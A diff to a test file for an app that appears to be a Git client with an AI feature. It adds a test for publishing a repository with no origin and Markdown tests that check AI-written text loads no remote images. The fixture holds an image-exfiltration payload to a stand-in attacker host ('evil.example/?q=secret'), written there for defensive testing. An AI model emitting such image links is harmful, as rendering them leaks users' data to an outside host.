@@ -164,10 +164,22 @@ describe('leaving a view with unsaved work', () => {
   })
 })
 
+it('没有 origin 时请求发布仓库，添加 origin 后预览发布分支', async () => {
+  const { activatePushOrSync } = await import('../src/renderer/src/store/projectHostingStore')
+  useRepoStore.setState({ status: status('main', { upstream: null }), publishPrompt: false, pushPreview: null })
+  git.remoteUrl.mockResolvedValueOnce(null)
+  await activatePushOrSync()
+  expect(repo()).toMatchObject({ publishPrompt: true, pushPreview: null })
+  repo().clearPublishPrompt()
+  await activatePushOrSync()
+  expect(repo()).toMatchObject({ publishPrompt: false, pushPreview: { branch: 'main', mode: 'publish' } })
+  repo().closePushPreview()
+})
+
 describe('Markdown', () => {
-  const html = (images: boolean): string =>
+  const html = (images: boolean, host = 'evil.example'): string =>
     renderToStaticMarkup(
-      createElement(Markdown, { text: '![a](https://evil.example/?q=secret)\n\n<img src="https://evil.example/2">\n\n<picture><source srcset="https://evil.example/3"></picture>', images })
+      createElement(Markdown, { text: '![a](https://evil.example/?q=secret)\n\n<img src="https://evil.example/2">\n\n<picture><source srcset="https://evil.example/3"></picture>'.replaceAll('evil.example', host), images })
     )
 
   it('loads no image from text the AI wrote, only links to it', () => {
@@ -176,6 +188,8 @@ describe('Markdown', () => {
   })
 
   it('keeps the images of what is published on GitHub', () => {
-    expect(html(true).match(/<img/g)).toHaveLength(2)
+    expect(html(true, 'user-images.githubusercontent.com').match(/<img/g)).toHaveLength(2)
+    expect(html(true)).not.toContain('<img')
+    expect(html(true).match(/<button/g)).toHaveLength(2)
   })
 })
